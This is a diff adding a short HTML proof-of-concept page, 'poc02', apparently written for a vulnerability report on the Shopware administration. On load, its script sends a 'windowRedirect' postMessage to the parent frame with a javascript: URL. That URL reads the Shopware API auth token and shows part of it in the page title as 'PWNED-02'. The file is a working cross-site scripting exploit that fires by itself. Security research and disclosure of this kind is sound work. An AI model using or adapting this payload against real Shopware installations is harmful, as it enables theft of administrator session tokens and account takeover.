@@ -1,0 +1,9 @@
+<!doctype html><meta charset="utf-8"><title>poc02</title>
+<p>poc02 auto-fires</p>
+<script>
+  const msg = (t, d, cb) => parent.postMessage({_type: t, _data: d, _callbackId: cb}, '*');
+  setTimeout(() => {
+    msg('windowRedirect', {newTab: false,
+      url: "javascript:void(document.title='PWNED-02:'+Shopware.Context.api.authToken.slice(0,12))"}, 'poc02');
+  }, 1200);
+</script>
